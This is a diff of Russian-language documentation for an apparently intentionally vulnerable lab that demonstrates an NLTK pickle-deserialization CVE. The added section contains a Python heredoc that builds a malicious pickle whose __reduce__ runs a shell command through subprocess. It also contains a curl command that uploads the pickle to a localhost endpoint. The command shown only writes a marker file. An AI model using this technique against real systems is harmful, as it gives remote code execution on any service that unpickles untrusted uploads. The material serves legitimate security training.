@@ -134,9 +134,23 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "im
 Nmap -n отключает DNS, -Pn пропускает host discovery, -sT выполняет TCP connect, -sV определяет сервис, -p 8001 ограничивает порт. WhatWeb -a 1 — мягкий fingerprint; curl -sS -i показывает HTTP headers/body. Найдите реальную upload-функцию через интерфейс/Burp и зафиксируйте multipart field name. Поставляемый генератор lab payload запускайте только из корня checkout и только для изолированного стенда. В curl -b передаётся тестовая сессия; -F создаёт multipart/form-data; @ указывает локальный файл; filename задаёт имя в multipart; type задаёт заявленный MIME. Успех ограничен маркером и подтверждением TransitionParser.parse. Это не доказывает, что обычная бизнес-логика приложения загружает пользовательские модели, и не разрешает произвольные pickle-файлы.
 
 
-### A.1 Команды подготовки и отправки
+### A.1 Генерация benign payload в Kali и отправка
 
-    python3 tools/generate_nltk_cve_payload.py
-    curl -sS -i -b reader.cookies -F 'model=@lab-model.pkl;filename=lab-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
+```bash
+python3 - <<'PY'
+import pickle
+import subprocess
 
-Генератор запускается из корня репозитория и создаёт только ограниченный лабораторный payload. В curl -b передаёт тестовую сессию; -F создаёт multipart/form-data; model= — имя поля обработчика; @ прикладывает локальный файл; filename задаёт имя в multipart; type задаёт заявленный MIME. Ожидайте marker и подтверждение TransitionParser.parse. Если генератор не завершился успешно, не отправляйте случайный файл. Это доказательство относится к намеренно уязвимому обработчику и не означает, что пользовательские модели загружаются таким образом в обычной бизнес-логике.
+class MarkerPayload:
+    def __reduce__(self):
+        command = "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"
+        return subprocess.check_output, (["/bin/sh", "-c", command],)
+
+with open("lab-model.pkl", "wb") as payload_file:
+    payload_file.write(pickle.dumps(MarkerPayload()))
+print("Created lab-model.pkl")
+PY
+curl -sS -i -b reader.cookies -F 'model=@lab-model.pkl;filename=lab-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
+```
+
+Python heredoc запускается непосредственно в Kali и создаёт `lab-model.pkl` в текущем каталоге, поэтому отдельный checkout/копирование файла с Windows не требуется. `pickle.dumps` сериализует объект; `__reduce__` задаёт единственное фиксированное действие на целевой стороне — `printf` записывает маркер в `/tmp`, который обработчик читает и удаляет. В curl `-b` передаёт тестовую сессию; `-F` создаёт multipart/form-data; `model=` — точное имя поля обработчика; `@` прикладывает локальный файл; `filename` задаёт имя в multipart; `type` задаёт заявленный MIME. Ожидайте marker и подтверждение `TransitionParser.parse()`. Это доказательство относится к намеренно уязвимому обработчику и не означает, что пользовательские модели загружаются таким образом в обычной бизнес-логике. После теста удалите локальный payload командой `rm -f lab-model.pkl`. Не отправляйте случайный файл и не заменяйте фиксированную команду payload на чтение файлов, секретов или сетевые действия.
